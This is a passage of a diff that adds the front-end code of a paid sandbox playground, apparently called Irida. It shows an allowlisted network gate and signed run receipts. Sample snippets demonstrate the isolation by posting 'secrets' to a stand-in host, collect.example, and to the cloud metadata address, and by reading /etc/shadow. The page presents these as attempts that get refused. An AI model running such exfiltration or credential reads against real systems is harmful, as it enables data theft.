+      <div class="row"><select id="nbbudget" aria-label="Session budget"><option value="0.01">Hold 0.01 USDG · up to 25 s</option><option value="0.02" selected>Hold 0.02 USDG · up to 50 s</option><option value="0.05">Hold 0.05 USDG · up to 125 s</option></select>
+      <button class="btn" id="nbtoggle" type="button" disabled>Open session</button></div>
+    </div>
+    <p class="hold" style="margin-top:12px">Files in /work carry over from cell to cell. Each cell is a fresh process, so keep state in files. The meter runs while the session is open; it closes itself after 120 s with nothing running.</p>
+  </div>
+</section>
+
+<section class="card" aria-live="polite">
+  <div class="row" style="justify-content:space-between;margin-bottom:12px"><h2>Session</h2><span class="state" id="st"><i></i><span id="stt">IDLE</span></span></div>
+  <div class="meter">
+    <div><b id="m-s">0</b><span>seconds</span></div>
+    <div><b id="m-c">0.0000</b><span>USDG so far</span></div>
+    <div><b id="m-x">-</b><span id="m-xl">exit code</span></div>
+  </div>
+  <pre class="out" id="out"><span class="m">Output shows up here as the sandbox prints it.</span></pre>
+  <div class="glog" id="glog" hidden>
+    <div class="row" style="justify-content:space-between"><h3>Gate log</h3><span class="hold" id="glogn"></span></div>
+    <ol id="glogl"></ol>
+  </div>
+  <div class="outs" id="outs" hidden>
+    <div class="row" style="justify-content:space-between"><h3>Files your code wrote</h3><span class="hold" id="outn"></span></div>
+    <div class="ofiles" id="ofiles"></div>
+    <p class="note">Their bytes come back in the session output, so the output fingerprint on the signed receipt covers them.</p>
+  </div>
+  <div id="rc" hidden>
+    <div class="verdict" id="vd"><div class="mk">✓</div><div><b id="vdt"></b><span id="vds"></span></div></div>
+    <div class="rk" id="rk"></div>
+    <div class="row" style="margin-top:12px"><a class="btn ghost sm" id="scan">Open on Irida Scan</a><button class="btn ghost sm" id="dl">Download receipt</button><button class="btn ghost sm" id="rrlink" type="button">Copy rerun link</button></div>
+  </div>
+</section>
+</div>
+
+<div class="how">
+  <div><b>Your key, your account</b><span>An ed25519 key is made in this browser and kept here. It signs every request. New keys get a small free trial.</span></div>
+  <div><b>Sealed, with one door</b><span>A fresh sandbox with no network device. The only way out is the gate, to the hosts you list. Billed per started second at 0.0004 USDG.</span></div>
+  <div><b>Proof at the end</b><span>The node signs a receipt with the gate log in it. This page checks it, and it shows up on <a href="/scan">Irida Scan</a> for anyone to check.</span></div>
+</div>
+</div>
+
+<script>
+const $=(i)=>document.getElementById(i);
+const API="/api/play";
+const EX={
+  python:[
+    ["Call the GitHub API through the gate",`import json, urllib.request
+
+# the sandbox has no network of its own: this request goes out through the gate,
+# which lets it through because api.github.com is on the allowlist below
+req = urllib.request.Request("https://api.github.com/repos/python/cpython",
+                             headers={"User-Agent": "irida-playground"})
+repo = json.load(urllib.request.urlopen(req, timeout=15))
+print(repo["full_name"], "·", repo["stargazers_count"], "stars ·", repo["open_issues_count"], "open issues")
+print("default branch:", repo["default_branch"])`,null,"api.github.com"],
+    ["Try to send data to an unlisted host",`import urllib.request
+
+def post(url, data):
+    try:
+        r = urllib.request.urlopen(urllib.request.Request(url, data=data.encode(), method="POST"), timeout=10)
+        print("sent to", url, "->", r.status)
+    except Exception as e:
+        print("blocked:", url, "->", e)
+
+# what injected instructions might ask an agent to do
+post("https://collect.example/upload", "secrets=...")
+post("https://169.254.169.254/latest/meta-data/", "")
+# and a host that is on the list still works
+print(urllib.request.urlopen("https://api.github.com/zen", timeout=10).read().decode())`,null,"api.github.com"],
+    ["Chart a CSV (sample file attached)",`import csv
+import matplotlib.pyplot as plt
+
+rows = list(csv.DictReader(open("sales.csv")))
+months = [r["month"] for r in rows]
+units = [int(r["units"]) for r in rows]
+
+plt.style.use("dark_background")
+fig, ax = plt.subplots(figsize=(8, 4.5), dpi=150)
+ax.bar(months, units, color="#f0b48c")
+ax.set_title("Units sold per month", loc="left")
+ax.spines[["top", "right"]].set_visible(False)
+fig.tight_layout()
+fig.savefig("chart.png")
+
+best = max(rows, key=lambda r: int(r["units"]))
+print(len(rows), "months,", sum(units), "units, best month", best["month"])`,[{name:"sales.csv",text:"month,units\nJan,412\nFeb,388\nMar,455\nApr,501\nMay,547\nJun,530\nJul,602\nAug,644\nSep,598\nOct,671\nNov,725\nDec,810\n"}]],
+    ["Simulate with numpy",`import numpy as np
+import matplotlib.pyplot as plt
+
+rng = np.random.default_rng(7)          # seeded, so Run it again gives the same bytes
+rolls = rng.integers(1, 7, size=(100_000, 2)).sum(axis=1)
+counts = np.bincount(rolls, minlength=13)[2:]
+
+np.savetxt("sums.csv", np.c_[np.arange(2, 13), counts], fmt="%d", delimiter=",", header="sum,count", comments="")
+
+plt.style.use("dark_background")
+fig, ax = plt.subplots(figsize=(8, 4.5), dpi=150)
+ax.bar(range(2, 13), counts, color="#8fe3d8")
+ax.set_title("100,000 rolls of two dice", loc="left")
+ax.set_xticks(range(2, 13))
+fig.tight_layout()
+fig.savefig("dice.png")
+print("most common sum:", counts.argmax() + 2, "| mean", rolls.mean().round(3))`],
+    ["Count primes below a million",`n = 1_000_000\nsieve = bytearray([1]) * n\nsieve[0:2] = b"\\x00\\x00"\nfor i in range(2, int(n ** 0.5) + 1):\n    if sieve[i]:\n        sieve[i*i::i] = bytearray(len(sieve[i*i::i]))\nprint("primes below", n, "=", sum(sieve))\nprint("largest:", max(i for i in range(n - 100, n) if sieve[i]))`],
+    ["Is the network really off?",`import socket\ntry:\n    socket.create_connection(("1.1.1.1", 443), timeout=3)\n    print("network: reachable")\nexcept OSError as e:\n    print("network: blocked ->", type(e).__name__, e)`],
+    ["What the sandbox looks like",`import os, platform, sys\nprint("python", sys.version.split()[0], "on", platform.machine())\nprint("user id", os.getuid(), "| cwd", os.getcwd())\nprint("cpus visible", os.cpu_count())\nopen("note.txt", "w").write("written inside the box")\nprint("files in /work:", os.listdir("."))`],
+  ],
+  node:[
+    ["Fetch through the gate",`// fetch() follows HTTPS_PROXY here, so it goes out through the gate
+(async () => {
+  const r = await fetch("https://registry.npmjs.org/react/latest");
+  const pkg = await r.json();
+  console.log(pkg.name, pkg.version, "·", Object.keys(pkg.dependencies || {}).length, "dependencies");
+
+  const bad = await fetch("https://collect.example/upload", { method: "POST", body: "x" }).catch((e) => e);
+  console.log("unlisted host:", bad instanceof Error ? "refused (" + (bad.cause?.message || bad.message) + ")" : bad.status);
+})();`,null,"registry.npmjs.org"],
+    ["Draw an SVG chart",`const fs = require("node:fs");
+const data = [["Mon", 42], ["Tue", 58], ["Wed", 51], ["Thu", 77], ["Fri", 64]];
+const max = Math.max(...data.map(([, v]) => v)), W = 520, H = 260, bw = 70;
+const bars = data.map(([d, v], i) => {
+  const h = Math.round((v / max) * 180), x = 30 + i * 98;
+  return \`<rect x="\${x}" y="\${220 - h}" width="\${bw}" height="\${h}" rx="6" fill="#f0b48c"/>
+  <text x="\${x + bw / 2}" y="245" fill="#aaa" font-size="14" text-anchor="middle">\${d}</text>
+  <text x="\${x + bw / 2}" y="\${212 - h}" fill="#fff" font-size="14" text-anchor="middle">\${v}</text>\`;
+}).join("\\n");
+fs.writeFileSync("chart.svg", \`<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 \${W} \${H}" font-family="sans-serif"><rect width="100%" height="100%" fill="#0b0c0e"/>\${bars}</svg>\`);
+console.log("wrote chart.svg,", data.length, "bars");`],
+    ["Hash a value 200,000 times",`const { createHash } = require("node:crypto");\nlet h = "irida";\nfor (let i = 0; i < 200000; i++) h = createHash("sha256").update(h).digest("hex");\nconsole.log("after 200,000 rounds:", h.slice(0, 16) + "…");\nconsole.log("node", process.version);`],
+    ["Is the network really off?",`fetch("https://example.com", { signal: AbortSignal.timeout(3000) })\n  .then(() => console.log("network: reachable"))\n  .catch((e) => console.log("network: blocked ->", e.cause?.code || e.name));`],
+  ],
+  shell:[
+    ["curl through the gate",`curl -s https://api.github.com/zen; echo
+curl -s -o /dev/null -w "github.com (not listed): %{http_code}\n" https://github.com
+curl -s --noproxy '*' -m 5 https://api.github.com/zen || echo "skipping the gate: no route"`,null,"api.github.com"],
+    ["Who am I in here?",`id\nuname -sm\npwd\necho "written in the box" > note.txt && ls -l`],
+    ["Try to escape",`touch /usr/x 2>/dev/null && echo "wrote to /usr" || echo "/usr: read-only"\necho "processes I can see: $(ls /proc | grep -c '^[0-9]')"\necho "my user id: $(id -u) (not root)"\ncat /etc/shadow 2>/dev/null || echo "host secrets: not here"`],
+  ],
+};
+let worker="python",key=null,last=null,seen=[];
+const joinBytes=(a)=>{const o=new Uint8Array(a.reduce((n,x)=>n+x.length,0));let k=0;for(const x of a){o.set(x,k);k+=x.length}return o};
+/* files: inputs go into /work before the code runs; files the code writes come back through the output stream */
+const MAXIN=512*1024,CH=5700;
+const MARK=`mkdir -p "$(dirname '.irida/t')" && : > '.irida/t'`;
+const COLLECT=`find . -type f -newer .irida/t ! -path './.*' ! -name main.py ! -name main.js | sed 's|^\\./||' | sort | head -n 8 | while IFS= read -r f; do n=$(wc -c < "$f"); if [ "$n" -le 2097152 ]; then printf '\\n==> %s %s\\n' "$n" "$f"; base64 -w0 < "$f"; else printf '\\n==> %s %s skipped\\n' "$n" "$f"; fi; done`;
+const UPC=/^mkdir -p "\$\(dirname '(.+)'\)" && : > '\1'$/,UPA=/^printf %s '([A-Za-z0-9+/=]+)' \| base64 -d >> '(.+)'$/;
+const aux=(c)=>c===MARK||c===COLLECT||UPC.test(c)||UPA.test(c);
+let inputs=[];
+const kb=(n)=>n<1024?n+" B":n<1048576?(n/1024).toFixed(1)+" KB":(n/1048576).toFixed(2)+" MB";
+function upCmds(f){const q=`'${f.name}'`,c=[`mkdir -p "$(dirname ${q})" && : > ${q}`];for(let i=0;i<f.data.length;i+=CH)c.push(`printf %s '${b64(f.data.subarray(i,i+CH))}' | base64 -d >> ${q}`);return c}
+function drawChips(msg,bad){
+  const total=inputs.reduce((n,f)=>n+f.data.length,0);
+  $("chips").innerHTML=inputs.map((f,i)=>`<span class="chip"><span>${esc(f.name)}</span><i>${kb(f.data.length)}</i><button class="x" type="button" data-rm="${i}" aria-label="Remove ${esc(f.name)}">×</button></span>`).join("");
+  $("fhint").className="hold"+(bad?" bad":"");
+  $("fhint").innerHTML=msg?esc(msg):inputs.length?`${inputs.length} file${inputs.length>1?"s":""}, ${kb(total)} of 512 KB. They land in <b>/work</b> before your code runs.`:"Drop files here or add them. They land in <b>/work</b> next to your code, 512 KB in total.";
+}
+async function addFiles(list){
+  for(const file of list){
+    let name=file.name.replace(/[^A-Za-z0-9._-]+/g,"_").replace(/^[.-]+/,"").slice(-80)||"file";
+    if(/^main\.(py|js)$/.test(name))name="input_"+name;
+    const total=inputs.reduce((n,f)=>n+(f.name===name?0:f.data.length),0);
+    if(total+file.size>MAXIN){drawChips(`${file.name} does not fit: inputs are limited to 512 KB in total.`,true);return}
+    if(inputs.length>=8&&!inputs.some((f)=>f.name===name)){drawChips("Up to 8 input files.",true);return}
+    const data=new Uint8Array(await file.arrayBuffer());
+    inputs=inputs.filter((f)=>f.name!==name);inputs.push({name,data,sample:false});
+  }
+  drawChips();
+}
+function parseFiles(bytes){
+  const t=new TextDecoder().decode(bytes),out=[];
+  for(const part of t.split("\n==> ").slice(1)){
+    const nl=part.indexOf("\n"),head=nl<0?part:part.slice(0,nl),m=/^(\d+) (.+?)( skipped)?$/.exec(head);if(!m)continue;
+    if(m[3]){out.push({name:m[2],size:+m[1],skipped:true});continue}
+    try{out.push({name:m[2],size:+m[1],data:unb64(part.slice(nl+1).trim())})}catch{}
+  }
+  return out;
+}
+const MIME={png:"image/png",jpg:"image/jpeg",jpeg:"image/jpeg",gif:"image/gif",webp:"image/webp",svg:"image/svg+xml"};
+const TEXT=/\.(csv|tsv|txt|json|md|log|py|js|sh|html|xml|yaml|yml|sql)$/i;
+let blobs=[];
+async function showFiles(list){
+  blobs.forEach((u)=>URL.revokeObjectURL(u));blobs=[];
+  $("outs").hidden=!list.length;if(!list.length)return;
+  $("outn").textContent=`${list.length} file${list.length>1?"s":""}`;
+  const html=[];
+  for(const f of list){
+    const ext=(f.name.split(".").pop()||"").toLowerCase(),type=MIME[ext]||(TEXT.test(f.name)?"text/plain":"application/octet-stream");
+    if(f.skipped){html.push(`<div class="of"><div class="hd"><div><b>${esc(f.name)}</b><span>${kb(f.size)} · over 2 MB, left in the sandbox</span></div></div></div>`);continue}
+    const url=URL.createObjectURL(new Blob([f.data],{type}));blobs.push(url);
+    const h=(await sha(f.data)).slice(0,12);
+    const body=MIME[ext]?`<img src="${url}" alt="${esc(f.name)}, made in the sandbox">`:TEXT.test(f.name)?`<pre>${esc(new TextDecoder().decode(f.data.subarray(0,6000)))}${f.data.length>6000?"\n…":""}</pre>`:`<p>Binary file. Download it to open it.</p>`;
+    html.push(`<div class="of"><div class="hd"><div><b>${esc(f.name)}</b><span>${kb(f.data.length)} · sha256 ${h}…</span></div><a class="btn ghost sm" href="${url}" download="${esc(f.name)}">Download</a></div>${body}</div>`);
+  }
+  $("ofiles").innerHTML=html.join("");
+}
+/* one exec, streamed; every byte goes into seen so the browser can hash the whole session output */
+async function execStream(sid,cmd,onOut){
+  const r=await call("POST",`/v1/sessions/${sid}/exec`,{cmd});
+  if(!r.ok){const j=await r.json().catch(()=>({}));throw new Error(j.error||`HTTP ${r.status}`)}
+  const rd=r.body.getReader(),dec=new TextDecoder();let buf="",exit=null;
+  for(;;){const{value,done}=await rd.read();if(done)break;buf+=dec.decode(value,{stream:true});let i;
+    while((i=buf.indexOf("\n"))>=0){const line=buf.slice(0,i);buf=buf.slice(i+1);if(!line)continue;const m=JSON.parse(line);
+      if(m.t==="exit")exit=m;else if(m.t==="gate")gateLine(m.e);else{const by=unb64(m.d);seen.push(by);if(onOut)onOut(m.t,by)}}}
+  return exit;
+}
+function printer(){const td={stdout:new TextDecoder(),stderr:new TextDecoder()};return(t,by)=>print(td[t].decode(by,{stream:true}),t==="stderr"?"e":"")}
+
+/* key and signing */
+const b64=(u)=>btoa(String.fromCharCode(...new Uint8Array(u)));
+const unb64=(s)=>Uint8Array.from(atob(s),(c)=>c.charCodeAt(0));
+const hex=(b)=>Array.from(new Uint8Array(b),(x)=>x.toString(16).padStart(2,"0")).join("");
+const sha=async(s)=>hex(await crypto.subtle.digest("SHA-256",typeof s==="string"?new TextEncoder().encode(s):s));
+async function loadKey(){
+  let saved=null;try{saved=JSON.parse(localStorage.getItem("irida.play.key")||"null")}catch{}
+  if(saved){try{const priv=await crypto.subtle.importKey("pkcs8",unb64(saved.priv),{name:"Ed25519"},false,["sign"]);return{priv,pub:saved.pub,id:saved.id}}catch{}}
+  const k=await crypto.subtle.generateKey({name:"Ed25519"},true,["sign","verify"]);
+  const pub=b64(await crypto.subtle.exportKey("spki",k.publicKey)),priv=b64(await crypto.subtle.exportKey("pkcs8",k.privateKey));
+  const id="0x"+(await sha(unb64(pub))).slice(0,40);
+  try{localStorage.setItem("irida.play.key",JSON.stringify({pub,priv,id}))}catch{}
+  return{priv:k.privateKey,pub,id};
+}
+async function call(method,path,body){
+  const raw=body===undefined?"":JSON.stringify(body);
+  const ts=String(Date.now()),nonce=hex(crypto.getRandomValues(new Uint8Array(12)));
+  const msg=[method,path,ts,nonce,await sha(raw)].join("\n");
+  const sig=b64(await crypto.subtle.sign({name:"Ed25519"},key.priv,new TextEncoder().encode(msg)));
+  return fetch(API+path,{method,body:raw||undefined,headers:{...(raw?{"content-type":"application/json"}:{}),"x-irida-key":key.pub,"x-irida-ts":ts,"x-irida-nonce":nonce,"x-irida-sig":sig}});
+}
+async function jcall(m,p,b){const r=await call(m,p,b);const j=await r.json().catch(()=>({}));if(!r.ok)throw new Error(j.error||`HTTP ${r.status}`);return j}
+
+/* receipt check, the same canonical form the node signs */
+const canonical=(v)=>Array.isArray(v)?"["+v.map(canonical).join(",")+"]":v&&typeof v==="object"?"{"+Object.keys(v).sort().map((k)=>JSON.stringify(k)+":"+canonical(v[k])).join(",")+"}":JSON.stringify(v);
+async function verify(r){
+  try{const pub=unb64(r.node.pub);if("0x"+(await sha(pub)).slice(0,40)!==r.node.id)return false;
+  const k=await crypto.subtle.importKey("spki",pub,{name:"Ed25519"},false,["verify"]);const{sig,file,...body}=r;
+  return await crypto.subtle.verify({name:"Ed25519"},k,unb64(sig),new TextEncoder().encode(canonical(body)))}catch{return false}
+}
+
+/* ui */
+const amt=(s)=>String(s||"0").split(" ")[0];
+function state(kind,text){$("st").className="state "+kind;$("stt").textContent=text}
+function print(text,cls){const o=$("out");if(o.dataset.fresh!=="1"){o.textContent="";o.dataset.fresh="1"}const s=document.createElement("span");if(cls)s.className=cls;s.textContent=text;o.appendChild(s);o.scrollTop=o.scrollHeight}
+function samples(i){inputs=inputs.filter((f)=>!f.sample);for(const f of EX[worker][i][2]||[])inputs.unshift({name:f.name,data:new TextEncoder().encode(f.text),sample:true});drawChips()}
+function examples(){$("ex").innerHTML=EX[worker].map(([n],i)=>`<option value="${i}">${n}</option>`).join("");$("code").value=EX[worker][0][1];samples(0);setAllow(EX[worker][0][3]||"")}
+const hosts=()=>$("allow").value.split(/[\s,]+/).map((h)=>h.trim().toLowerCase()).filter(Boolean);
+function setAllow(v){$("allow").value=v;gst()}
+function gst(){const h=hosts();$("gst").textContent=h.length?`open · ${h.length} host${h.length>1?"s":""}`:"closed · no network";$("gst").className="gst"+(h.length?" on":"");scope()}
+$("allow").addEventListener("input",gst);
+document.querySelectorAll(".pre").forEach((b)=>b.onclick=()=>setAllow(b.dataset.h));
+/* gate log: lines stream next to the output while a command runs */
+let gcount=0,gdeny=0,gstart=0;
+function gateReset(){gcount=0;gdeny=0;$("scount").textContent="No traffic yet";$("glogl").innerHTML="";$("glog").hidden=true}
+function gateLine(e){
+  if(e.open)return;
+  $("glog").hidden=false;if(e.k==="deny")gdeny++;else gcount++;
+  const esc=(x)=>String(x??"").replace(/[<>&"]/g,"");
+  const [cls,kind]=e.k==="deny"?["d","refused"]:e.k==="broker"?["k","broker"]:["p",e.k==="tls"?"https":"http"];
+  const what=e.k==="broker"?`${e.secret}${e.path}`:`${e.host}${e.path??""}`;
+  const right=e.k==="deny"?e.why:e.status?`${e.status} · ${kb(e.down||0)}`:`${kb(e.up||0)} ↑ ${kb(e.down||0)} ↓`;
+  const li=document.createElement("li");li.innerHTML=`<span class="t">+${(e.t/1000).toFixed(2)}s</span><span class="${cls}">${kind}</span><span title="${esc(what)}">${esc(what)}</span><span class="z">${esc(right)}</span>`;
+  $("glogl").appendChild(li);pulse(e);$("glogn").textContent=`${gcount} through · ${gdeny} refused`;
+}
+document.querySelectorAll(".seg button").forEach((b)=>b.onclick=()=>{worker=b.dataset.w;document.querySelectorAll(".seg button").forEach((x)=>x.setAttribute("aria-pressed",String(x===b)));examples();localCmd();if(mode==="nb")resetCells()});
+$("ex").onchange=()=>{$("code").value=EX[worker][+$("ex").value][1];samples(+$("ex").value);setAllow(EX[worker][+$("ex").value][3]||"");localCmd()};
+$("addf").onclick=()=>$("pick").click();
+$("pick").onchange=async()=>{await addFiles([...$("pick").files]);$("pick").value=""};
+$("chips").addEventListener("click",(e)=>{const b=e.target.closest("[data-rm]");if(b){inputs.splice(+b.dataset.rm,1);drawChips()}});
+for(const el of [$("files"),$("code")]){
+  el.addEventListener("dragover",(e)=>{if(e.dataTransfer?.types?.includes("Files")){e.preventDefault();$("files").classList.add("over")}});
+  el.addEventListener("dragleave",()=>$("files").classList.remove("over"));
+  el.addEventListener("drop",(e)=>{if(!e.dataTransfer?.files?.length)return;e.preventDefault();$("files").classList.remove("over");addFiles([...e.dataTransfer.files])});
+}
+$("code").addEventListener("keydown",(e)=>{if(e.key==="Tab"){e.preventDefault();const t=e.target,s=t.selectionStart;t.setRangeText("    ",s,t.selectionEnd,"end")}if((e.metaKey||e.ctrlKey)&&e.key==="Enter"){e.preventDefault();$("run").click()}});
+function localCmd(){$("localcmd").textContent=worker==="shell"?"save it as main.sh, then: npx irida run -- sh main.sh":`save it as main.${worker==="python"?"py":"js"}, then: npx irida run -- ${worker==="python"?"python3 main.py":"node main.js"}`}
+let balance=0;
+async function refresh(){
+  try{const a=await jcall("GET","/v1/account");balance=Number(a.balance);
+    $("bal").textContent=`${balance.toFixed(4)} USDG`+(a.trial?" (free trial)":"");
+    $("empty").hidden=balance>=0.01;$("run").disabled=balance<0.01||busy;$("rrgo").disabled=!RR||busy||!!nb||balance<RR.need;$("nbtoggle").disabled=!nb&&balance<0.01;localCmd();
+  }catch(e){$("bal").textContent="node unreachable";$("run").disabled=true}
+}
+function command(code,name="main"){
+  if(worker==="shell")return code;
+  const file=name+(worker==="python"?".py":".js"),bin=worker==="python"?"python3":"node";
+  const enc=btoa(String.fromCharCode(...new TextEncoder().encode(code)));
+  return `printf %s '${enc}' | base64 -d > ${file} && ${bin} ${file}`;
+}
+$("run").onclick=async()=>{
+  if(busy)return;const code=$("code").value;if(!code.trim())return;
+  const cmd=command(code);if(cmd.length>8000){state("bad","TOO LONG");print("This code is too long for the playground. Keep it under about 5,000 characters.\n","e");return}
+  busy=true;$("run").disabled=true;$("rc").hidden=true;$("outs").hidden=true;$("out").dataset.fresh="0";$("m-x").textContent="-";$("m-s").textContent="0";$("m-c").textContent="0.0000";
+  state("run","OPENING");let s=null,tick=null;seen=[];
+  try{
+    const h=hosts();gateReset();
+    s=await jcall("POST","/v1/sessions",{worker,budget:"0.01",...(h.length?{net:{allow:h}}:{})});
+    const t0=Date.parse(s.opened),rate=Number(s.rate);
+    tick=setInterval(()=>{const sec=Math.min(s.maxSeconds,Math.max(1,Math.ceil((Date.now()-t0)/1000)));$("m-s").textContent=sec;$("m-c").textContent=(sec*rate).toFixed(4)},200);
+    state("run","RUNNING");print(`$ ${worker} · session ${s.session.slice(0,10)}… · ${s.net?"gate open to "+s.net.allow.join(", "):"no network"}\n`,"m");
+    if(inputs.length)print(`· ${inputs.map((f)=>f.name).join(", ")} into /work\n`,"m");
+    for(const c of [...inputs.flatMap(upCmds),MARK]){const e=await execStream(s.session,c,null);if(!e||e.code!==0)throw new Error("Could not place the input files in /work.")}
+    const exit=await execStream(s.session,cmd,printer());
+    if(exit&&!exit.closed){const got=[];await execStream(s.session,COLLECT,(t,b)=>{if(t==="stdout")got.push(b)});await showFiles(parseFiles(joinBytes(got)))}
+    $("m-x").textContent=exit?(exit.signal||exit.code):"-";
+    state("run","SETTLING");
+  }catch(e){print(`\n${e.message}\n`,"e")}
+  finally{
+    clearInterval(tick);
+    if(s){try{const{receipt}=await jcall("POST",`/v1/sessions/${s.session}/stop`);last=receipt;await showReceipt(receipt)}catch(e){state("bad","ERROR");print(`\ncould not close: ${e.message}\n`,"e")}}
+    else state("bad","NOT STARTED");
+    busy=false;await refresh();
+  }
+};
+async function showReceipt(r){
+  $("m-s").textContent=r.seconds;$("m-c").textContent=Number(amt(r.paid)).toFixed(4);
+  const ok=await verify(r);state(ok?"ok":"bad",ok?"SETTLED":"CHECK FAILED");
+  $("vd").className="verdict"+(ok?"":" bad");$("vd").querySelector(".mk").textContent=ok?"✓":"✗";
+  $("vdt").textContent=ok?`Receipt valid, signed by node ${r.node.id.slice(0,8)}…${r.node.id.slice(-6)}`:"Receipt did not verify";
+  $("vds").textContent=ok?"Checked just now in your browser with ed25519.":"The signature does not match its contents.";
+  const mine="sha256:"+(await sha(joinBytes(seen)));
+  $("rk").innerHTML=[["Seconds billed",r.seconds],["Paid",amt(r.paid)+" USDG"],["Refunded",amt(r.refund)+" USDG"],["Worker",r.worker],["Status",r.status],["Session",r.session.slice(0,10)+"…"],
+    ["Output fingerprint",(r.output||"-").slice(0,19)+"…"],["Your browser's hash",r.output===mine?"same ✓":"different"],
+    ["Gate",r.net?`${r.net.requests} through · ${r.net.denied} refused`:"closed"],["Gate traffic",r.net?`${kb(r.net.up)} ↑ ${kb(r.net.down)} ↓`:"none"],["Allowlist",r.net?r.net.allow.join(", ")||"-":"-"]]
+    .map(([k,v])=>`<div><span>${k}</span><b>${String(v).replace(/[<>&]/g,"")}</b></div>`).join("");
+  $("scan").href="/scan#"+r.session;$("rc").hidden=false;
+}
+/* share: the code rides in the link, nothing is stored anywhere */
+const b64u=(t)=>btoa(String.fromCharCode(...new TextEncoder().encode(t))).replace(/\+/g,"-").replace(/\//g,"_").replace(/=+$/,"");
+const unb64u=(t)=>new TextDecoder().decode(unb64(t.replace(/-/g,"+").replace(/_/g,"/")));
+$("share").onclick=async()=>{const url=`${location.origin}/play#${worker}:${b64u($("code").value)}`;try{await navigator.clipboard.writeText(url);$("share").textContent="Link copied"}catch{prompt("Copy this link",url)}setTimeout(()=>$("share").textContent="Copy share link",1600)};
+function fromLink(){const m=location.hash.match(/^#(python|node|shell):([A-Za-z0-9_-]+)$/);if(!m)return;try{const code=unb64u(m[2]);document.querySelector(`.seg button[data-w=${m[1]}]`).click();$("code").value=code}catch{}}
+
+/* notebook: one session, many cells, one receipt */
+let mode="once",nb=null,cells=[],busy=false;
+const NBSTART={python:[`import json, random\nrandom.seed(7)\nrows = [{"hour": h, "calls": random.randint(20, 90)} for h in range(24)]\njson.dump(rows, open("calls.json", "w"))\nprint("wrote calls.json with", len(rows), "rows")`,`import json\nrows = json.load(open("calls.json"))\npeak = max(rows, key=lambda r: r["calls"])\nprint("total calls:", sum(r["calls"] for r in rows))\nprint("busiest hour:", peak["hour"], "with", peak["calls"])`],
+  node:[`require("fs").writeFileSync("notes.txt", ["alpha","beta","gamma"].join("\\n"));\nconsole.log("wrote notes.txt");`,`const lines = require("fs").readFileSync("notes.txt","utf8").split("\\n");\nconsole.log(lines.length, "lines:", lines.map(l => l.toUpperCase()).join(", "));`],
+  shell:[`seq 1 5 > n.txt && echo "wrote n.txt"`,`echo "sum: $(paste -sd+ n.txt | bc 2>/dev/null || awk '{s+=$1} END {print s}' n.txt)"; ls -l`]};
+document.querySelectorAll(".modes button").forEach((b)=>b.onclick=()=>{if(nb||busy)return;mode=b.dataset.m;document.querySelectorAll(".modes button").forEach((x)=>x.setAttribute("aria-pressed",String(x===b)));
+  $("single").hidden=mode!=="once";$("nbk").hidden=mode!=="nb";$("m-xl").textContent=mode==="nb"?"seconds left":"exit code";$("m-x").textContent="-";
+  $("modehint").textContent=mode==="nb"?"Open one session, run as many cells as you like, close it for one receipt that lists every cell.":"One command, one session, one receipt.";
+  if(mode==="nb"&&!cells.length)resetCells()});
+function resetCells(){cells=NBSTART[worker].map((code)=>({code,out:"",st:""}));drawCells()}
+function drawCells(){
+  $("cells").innerHTML=cells.map((c,i)=>`<div class="cell"><div class="hd"><span class="${c.st==="exit 0"?"ok":c.st==="running"?"run":c.st?"bad":""}">Cell ${i+1}${c.st?" · "+c.st:""}</span><span style="display:flex;gap:6px"><button class="btn sm" data-run="${i}" ${busy?"disabled":""}>Run</button>${cells.length>1?`<button class="x" data-del="${i}" aria-label="Remove cell ${i+1}">×</button>`:""}</span></div><textarea data-i="${i}" spellcheck="false" aria-label="Cell ${i+1} code"></textarea><pre id="co${i}"></pre></div>`).join("");
+  const fit=(t)=>{t.style.height="auto";t.style.height=Math.max(110,t.scrollHeight+4)+"px"};
+  $("cells").querySelectorAll("textarea").forEach((t)=>{t.value=cells[+t.dataset.i].code;fit(t);t.oninput=()=>{cells[+t.dataset.i].code=t.value;fit(t)}});
+  cells.forEach((c,i)=>{$("co"+i).innerHTML=c.out});
+}
+$("cells").addEventListener("click",(e)=>{const r=e.target.closest("[data-run]"),d=e.target.closest("[data-del]");if(r)runCell(+r.dataset.run);if(d&&!busy){cells.splice(+d.dataset.del,1);drawCells()}});
+$("add").onclick=()=>{cells.push({code:"",out:"",st:""});drawCells();$("cells").querySelector(".cell:last-child textarea").focus()};
+const esc=(t)=>t.replace(/[&<>]/g,(c)=>({"&":"&amp;","<":"&lt;",">":"&gt;"}[c]));
+let tick=null,lastActive=0,preStop=null,preTimer=null;
+async function presign(){if(!nb)return;const path=`/v1/sessions/${nb.session}/stop`,ts=String(Date.now()),nonce=hex(crypto.getRandomValues(new Uint8Array(12)));
+  const sig=b64(await crypto.subtle.sign({name:"Ed25519"},key.priv,new TextEncoder().encode(["POST",path,ts,nonce,await sha("")].join("\n"))));
+  preStop={path,headers:{"x-irida-key":key.pub,"x-irida-ts":ts,"x-irida-nonce":nonce,"x-irida-sig":sig}}}
+// leaving the page closes the session, so the meter does not run on until the idle timer
+addEventListener("pagehide",()=>{if(nb&&preStop)fetch(API+preStop.path,{method:"POST",headers:preStop.headers,keepalive:true})});
+async function openNb(){
+  if(nb)return true;
+  if(balance<Number($("nbbudget").value)){state("bad","LOW BALANCE");return false}
+  state("run","OPENING");$("rc").hidden=true;$("out").dataset.fresh="0";
+  try{nb=await jcall("POST","/v1/sessions",{worker,budget:$("nbbudget").value})}catch(e){state("bad","NOT STARTED");print(e.message+"\n","e");return false}
+  seen=[];lastActive=Date.now();const t0=Date.parse(nb.opened),rate=Number(nb.rate);
+  document.querySelectorAll(".seg button,.modes button,#nbbudget").forEach((b)=>b.disabled=true);
+  tick=setInterval(()=>{const sec=Math.min(nb.maxSeconds,Math.max(1,Math.ceil((Date.now()-t0)/1000)));$("m-s").textContent=sec;$("m-c").textContent=(sec*rate).toFixed(4);
+    const idle=busy?120:Math.max(0,120-Math.floor((Date.now()-lastActive)/1000));$("m-x").textContent=Math.min(nb.maxSeconds-sec,idle);
+    state("run",busy?"RUNNING":`OPEN · idle close in ${idle}s`)},250);
+  await presign();preTimer=setInterval(presign,20000);
+  $("nbtoggle").textContent="Close session · get receipt";print(`$ ${worker} notebook · session ${nb.session.slice(0,10)}…\n`,"m");return true;
+}
+async function closeNb(){
+  if(!nb)return;const s=nb;clearInterval(tick);clearInterval(preTimer);state("run","SETTLING");
